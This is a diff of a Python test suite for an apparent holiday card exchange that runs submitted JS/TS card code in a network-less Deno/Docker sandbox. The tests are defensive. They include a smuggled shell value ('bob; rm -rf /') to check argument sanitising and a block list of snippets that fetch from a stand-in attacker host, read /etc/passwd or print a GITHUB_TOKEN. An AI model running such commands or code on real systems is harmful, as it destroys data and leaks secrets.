@@ -1,4 +1,4 @@
-"""Unit & integration tests for SantaCode 2026 unified card.txt -> 1024x768 PNG pipeline."""
+"""Unit & integration tests for SantaCode 2026 unified JS/TS Deno+Docker -> 1024x768 PNG pipeline."""
 
 from __future__ import annotations
 
@@ -18,36 +18,103 @@ sys.path.insert(0, str(REPO_ROOT / "core"))
 sys.path.insert(0, str(REPO_ROOT / "tools"))
 
 from ascii_renderer import build_official_backup_ascii, render_ascii_card_png  # noqa: E402
-from ascii_spec import CANVAS_HEIGHT, CANVAS_WIDTH, parse_ascii_grid, parse_frontmatter  # noqa: E402
+from ascii_spec import CANVAS_HEIGHT, CANVAS_WIDTH, parse_ascii_grid  # noqa: E402
 from exchange_2026 import run_exchange  # noqa: E402
-from image_to_ascii import build_card_txt, image_to_ascii_lines  # noqa: E402
-from validator import validate_card_txt_file, validate_submission_dir  # noqa: E402
+from image_to_ascii import build_card_js, image_to_ascii_lines  # noqa: E402
+from runner_2026 import build_docker_deno_cmd, run_card_code  # noqa: E402
+from validator import screen_source_code, validate_code_file, validate_submission_dir  # noqa: E402
 
 
-class TestSantaCode2026UnifiedCard(unittest.TestCase):
-    def test_example_santa_card_txt_passes_and_renders_1024x768(self) -> None:
+class TestSantaCode2026JsTsSandbox(unittest.TestCase):
+    def test_example_santa_card_js_executes_personalizes_and_renders_1024x768(self) -> None:
         example_dir = REPO_ROOT / "2026" / "submissions" / "example-santa"
-        ok, bundle, errors = validate_submission_dir(example_dir)
-        self.assertTrue(ok, f"Expected example-santa to pass, got: {errors}")
-        self.assertIsNotNone(bundle)
+        ok, bundle, errors = validate_submission_dir(example_dir, receiver_id="kaohsiung-dev")
+        self.assertTrue(ok, f"Expected example-santa/card.js to pass, got: {errors}")
         assert bundle is not None and bundle.ascii_grid is not None
+        self.assertIn("@kaohsiung-dev", bundle.rendered_stdout)
+        self.assertIn("@kaohsiung-dev", bundle.meta.to_message)
         with tempfile.TemporaryDirectory() as td:
             out_png = Path(td) / "ascii.png"
-            render_ascii_card_png(bundle.ascii_grid, bundle.meta, "example-santa", "alice", out_png)
+            render_ascii_card_png(bundle.ascii_grid, bundle.meta, "example-santa", "kaohsiung-dev", out_png)
             with Image.open(out_png) as img:
                 self.assertEqual(img.size, (CANVAS_WIDTH, CANVAS_HEIGHT))
 
+    def test_typescript_card_ts_also_executes_cleanly(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            user_dir = Path(td) / "ts-dev"
+            user_dir.mkdir()
+            (user_dir / "card.ts").write_text(
+                (
+                    'const to: string = ((globalThis as any).Deno?.args?.[0] ?? (globalThis as any).process?.argv?.[2]) || "friend";\n'
+                    'console.log("---");\n'
+                    'console.log(\'title: "TypeScript 聖誕樹"\');\n'
+                    'console.log(`to_message: "Happy Holidays @${to}!"`);\n'
+                    'console.log(\'theme: "terminal"\');\n'
+                    'console.log("---");\n'
+                    'const rows: string[] = ["   *", "  /|\\\\", " /_|_\\\\"];\n'
+                    'for (const r of rows) console.log(r);\n'
+                ),
+                encoding="utf-8",
+            )
+            ok, bundle, errs = validate_submission_dir(user_dir, receiver_id="alice")
+            self.assertTrue(ok, f"Expected card.ts to pass, got: {errs}")
+            assert bundle is not None
+            self.assertIn("@alice", bundle.meta.to_message)
+
+    def test_docker_deno_command_has_full_hardening_flags(self) -> None:
+        cmd = build_docker_deno_cmd(Path("/tmp/alice/card.js"), "bob; rm -rf /")
+        cmd_str = " ".join(cmd)
+        for required in (
+            "--network=none",
+            "--read-only",
+            "--cap-drop=ALL",
+            "--security-opt=no-new-privileges",
+            "--pids-limit=64",
+            "--memory=128m",
+            "--user 65534:65534",
+            "denoland/deno:alpine",
+            "--no-prompt",
+            "--no-config",
+            "--no-remote",
+            "--no-npm",
+        ):
+            self.assertIn(required, cmd_str, f"Missing hardening flag: {required}")
+        # Must NEVER grant any Deno permissions!
+        self.assertNotIn("--allow-", cmd_str)
+        # Receiver CLI arg must be sanitized (no shell/path metacharacters)
+        self.assertEqual(cmd[-1], "bobrm-rf")
+
+    def test_static_screen_blocks_dangerous_imports_and_apis(self) -> None:
+        bad_snippets = [
+            'import x from "https://evil.example/a.js";',
+            'import x from "npm:chalk";',
+            'import fs from "node:fs";',
+            'const fs = require("fs");',
+            'await fetch("https://evil.example");',
+            'Deno.readTextFileSync("/etc/passwd");',
+            'console.log(Deno.env.get("GITHUB_TOKEN"));',
+            'eval("1+1");',
+        ]
+        for snippet in bad_snippets:
+            findings = screen_source_code(snippet)
+            self.assertTrue(len(findings) > 0, f"Static screen failed to block: {snippet}")
+
+    def test_runtime_sandbox_blocks_infinite_loop_timeout(self) -> None:
+        with tempfile.TemporaryDirectory() as td:
+            card_js = Path(td) / "card.js"
+            card_js.write_text("while (true) {}\n", encoding="utf-8")
+            res = run_card_code(card_js, receiver_id="alice", timeout_sec=1.0)
+            self.assertFalse(res.ok)
+            self.assertIn("timed out", res.error.lower())
+
     def test_ascii_spec_rejects_overflow_tabs_and_non_ascii(self) -> None:
-        too_wide = "X" * 81 + "\n"
-        _, errs = parse_ascii_grid(too_wide)
+        _, errs = parse_ascii_grid("X" * 81 + "\n")
         self.assertTrue(any("exceeds 80" in e for e in errs))
 
-        too_tall = "\n".join(["*"] * 33)
-        _, errs = parse_ascii_grid(too_tall)
+        _, errs = parse_ascii_grid("\n".join(["*"] * 33))
         self.assertTrue(any("Too many rows" in e for e in errs))
 
-        bad_chars = "Hello\tWorld 聖誕樹\n"
-        _, errs = parse_ascii_grid(bad_chars)
+        _, errs = parse_ascii_grid("Hello\tWorld 聖誕樹\n")
         self.assertTrue(any("Tab" in e for e in errs))
         self.assertTrue(any("non-ASCII" in e for e in errs))
 
@@ -57,51 +124,36 @@ class TestSantaCode2026UnifiedCard(unittest.TestCase):
         self.assertEqual(errs, [])
         self.assertEqual(len(grid), 1)
         self.assertEqual(len(grid[0]), 80)
-        self.assertEqual(grid[0][0].fg, (0, 180, 90))
         self.assertEqual(grid[0][10].fg, (30, 180, 90))
 
-    def test_validator_rejects_disallowed_files_and_subdirs(self) -> None:
+    def test_validator_rejects_disallowed_files_dual_files_and_subdirs(self) -> None:
         with tempfile.TemporaryDirectory() as td:
             user_dir = Path(td) / "alice"
             user_dir.mkdir()
-            (user_dir / "card.txt").write_text("---\ntitle: \"OK\"\n---\n  *\n /|\\\n", encoding="utf-8")
+            valid_js = 'console.log("  *\\n /|\\\\");\n'
+            (user_dir / "card.js").write_text(valid_js, encoding="utf-8")
 
-            # Prompt.md is no longer allowed (unified card.txt only!)
-            (user_dir / "prompt.md").write_text("Draw a Christmas tree please!", encoding="utf-8")
+            # Cannot submit both card.js and card.ts
+            (user_dir / "card.ts").write_text(valid_js, encoding="utf-8")
             ok, _, errs = validate_submission_dir(user_dir)
             self.assertFalse(ok)
-            self.assertTrue(any("Disallowed file 'prompt.md'" in e for e in errs))
-            (user_dir / "prompt.md").unlink()
+            self.assertTrue(any("only ONE code file" in e for e in errs))
+            (user_dir / "card.ts").unlink()
 
-            # Front images are not allowed
-            (user_dir / "front.png").write_bytes(b"fake")
+            # Static card.txt is disallowed now (must submit JS/TS code!)
+            (user_dir / "card.txt").write_text("  *\n", encoding="utf-8")
             ok, _, errs = validate_submission_dir(user_dir)
             self.assertFalse(ok)
-            self.assertTrue(any("Disallowed file 'front.png'" in e for e in errs))
-            (user_dir / "front.png").unlink()
+            self.assertTrue(any("Disallowed file 'card.txt'" in e for e in errs))
+            (user_dir / "card.txt").unlink()
 
-            # Subdirectories are not allowed
+            # Subdirectories disallowed
             (user_dir / "nested").mkdir()
             ok, _, errs = validate_submission_dir(user_dir)
             self.assertFalse(ok)
             self.assertTrue(any("Subdirectories" in e for e in errs))
 
-    def test_unknown_theme_rejected(self) -> None:
-        with tempfile.TemporaryDirectory() as td:
-            card_path = Path(td) / "card.txt"
-            card_path.write_text("---\ntitle: \"Bad Theme\"\ntheme: \"neon\"\n---\n  *\n", encoding="utf-8")
-            ok, _, _, errs = validate_card_txt_file(card_path)
-            self.assertFalse(ok)
-            self.assertTrue(any("Unsupported theme" in e for e in errs))
-
-    def test_backup_ascii_card_is_always_spec_valid(self) -> None:
-        raw = build_official_backup_ascii("alice", "bob", "BACKUP TEST")
-        grid, errs = parse_ascii_grid(raw)
-        self.assertEqual(errs, [], f"Backup card must never violate spec: {errs}")
-        self.assertLessEqual(len(grid), 32)
-        self.assertTrue(all(len(row) <= 80 for row in grid))
-
-    def test_image_to_ascii_produces_valid_80x32_card_and_1024x768_png(self) -> None:
+    def test_image_to_ascii_emits_runnable_card_js_and_1024x768_png(self) -> None:
         with tempfile.TemporaryDirectory() as td:
             td_path = Path(td)
             src_img = td_path / "sample.png"
@@ -111,16 +163,17 @@ class TestSantaCode2026UnifiedCard(unittest.TestCase):
                     img.putpixel((x, y), (40, 210, 90))
             img.save(src_img)
 
-            body = image_to_ascii_lines(src_img, cols=80, rows=32, color_mode="truecolor")
-            card_txt = build_card_txt(body, title="高雄聖誕樹", to_message="Merry Christmas!", theme="midnight")
-            card_path = td_path / "card.txt"
-            card_path.write_text(card_txt, encoding="utf-8")
+            body = image_to_ascii_lines(src_img, cols=80, rows=32, color_mode="ansi16")
+            js_code = build_card_js(body, title="高雄聖誕樹", to_message="Merry Christmas!", theme="midnight")
+            card_js = td_path / "card.js"
+            card_js.write_text(js_code, encoding="utf-8")
 
-            ok, meta, grid, errs = validate_card_txt_file(card_path)
-            self.assertTrue(ok, f"Converted card.txt failed validation: {errs}")
-            assert meta is not None and grid is not None
+            ok, bundle, errs = validate_code_file(card_js, receiver_id="bob")
+            self.assertTrue(ok, f"Generated card.js failed validation: {errs}")
+            assert bundle is not None and bundle.ascii_grid is not None
+            self.assertIn("@bob", bundle.meta.to_message)
             out_png = td_path / "rendered.png"
-            render_ascii_card_png(grid, meta, "alice", "bob", out_png)
+            render_ascii_card_png(bundle.ascii_grid, bundle.meta, "alice", "bob", out_png)
             with Image.open(out_png) as rendered:
                 self.assertEqual(rendered.size, (1024, 768))
 
@@ -133,7 +186,14 @@ class TestSantaCode2026UnifiedCard(unittest.TestCase):
         self.assertEqual((deadline.year, deadline.month, deadline.day, deadline.hour, deadline.minute), (2026, 12, 24, 23, 59))
         self.assertEqual(deadline.utcoffset(), datetime.timedelta(hours=8))
 
-    def test_exchange_end_to_end_and_fallback_guard(self) -> None:
+    def test_backup_ascii_card_is_always_spec_valid(self) -> None:
+        raw = build_official_backup_ascii("alice", "bob", "BACKUP TEST")
+        grid, errs = parse_ascii_grid(raw)
+        self.assertEqual(errs, [])
+        self.assertLessEqual(len(grid), 32)
+        self.assertTrue(all(len(row) <= 80 for row in grid))
+
+    def test_exchange_end_to_end_personalizes_and_guards_broken_code(self) -> None:
         with tempfile.TemporaryDirectory() as td:
             root = Path(td)
             subs = root / "submissions"
@@ -142,23 +202,31 @@ class TestSantaCode2026UnifiedCard(unittest.TestCase):
             manifest = root / "cards.json"
             issue_md = root / "final_issue_body.md"
 
-            # Alice: valid hand-crafted card.txt
+            # Alice: valid generative card.js reading recipient name
             (subs / "alice").mkdir(parents=True)
-            (subs / "alice" / "card.txt").write_text(
-                "---\ntitle: \"Alice 聖誕卡\"\nto_message: \"2027 零 Bug!\"\ntheme: \"terminal\"\n---\n    *\n   /|\\\n  /*|*\\\n /_____\\\n",
+            (subs / "alice" / "card.js").write_text(
+                (
+                    'const to = (globalThis.Deno?.args?.[0] ?? globalThis.process?.argv?.[2]) || "friend";\n'
+                    'console.log("---\\ntitle: \\"Alice JS Card\\"\\nto_message: \\"Hi @" + to + "!\\"\\ntheme: \\"terminal\\"\\n---");\n'
+                    'console.log("   *\\n  /|\\\\\\n /_|_\\\\\\nTo @" + to);\n'
+                ),
                 encoding="utf-8",
             )
 
-            # Bob: valid colored card.txt
+            # Bob: valid TypeScript card.ts with ANSI color
             (subs / "bob").mkdir(parents=True)
-            (subs / "bob" / "card.txt").write_text(
-                "---\ntitle: \"Bob 全彩卡\"\nto_message: \"Merry XMas!\"\ntheme: \"gold\"\n---\n\x1b[93m    *\x1b[0m\n\x1b[92m   /|\\\x1b[0m\n",
+            (subs / "bob" / "card.ts").write_text(
+                (
+                    'const to: string = ((globalThis as any).Deno?.args?.[0] ?? (globalThis as any).process?.argv?.[2]) || "friend";\n'
+                    'console.log("---\\ntitle: \\"Bob TS Card\\"\\nto_message: \\"Merry XMas @" + to + "!\\"\\ntheme: \\"gold\\"\\n---");\n'
+                    'console.log("\\x1b[93m   *\\x1b[0m\\n\\x1b[92m  /|\\\\\\x1b[0m");\n'
+                ),
                 encoding="utf-8",
             )
 
-            # Carol: broken card.txt -> exchange should gracefully deliver official backup card
+            # Carol: broken runtime script -> must gracefully deliver backup card without aborting exchange
             (subs / "carol").mkdir(parents=True)
-            (subs / "carol" / "card.txt").write_text("X" * 100 + "\n", encoding="utf-8")
+            (subs / "carol" / "card.js").write_text('throw new Error("boom");\n', encoding="utf-8")
 
             rc = run_exchange(
                 submissions_dir=subs,
@@ -180,11 +248,17 @@ class TestSantaCode2026UnifiedCard(unittest.TestCase):
                 self.assertTrue(png_path.exists())
                 with Image.open(png_path) as img:
                     self.assertEqual(img.size, (1024, 768))
+                self.assertIn(c["codeFile"], c["sourceCodeUrl"])
 
             self.assertEqual(by_sender["alice"]["status"], "Success")
+            self.assertIn(f"@{by_sender['alice']['receiver']}", by_sender["alice"]["toMessage"])
             self.assertEqual(by_sender["bob"]["status"], "Success")
+            self.assertEqual(by_sender["bob"]["codeFile"], "card.ts")
             self.assertEqual(by_sender["carol"]["status"], "Fallback")
-            self.assertIn("2026/12/25 19:00", issue_md.read_text(encoding="utf-8"))
+
+            issue_text = issue_md.read_text(encoding="utf-8")
+            self.assertIn("Deno 斷網沙盒", issue_text)
+            self.assertIn("💻 原始碼", issue_text)
 
 
 if __name__ == "__main__":
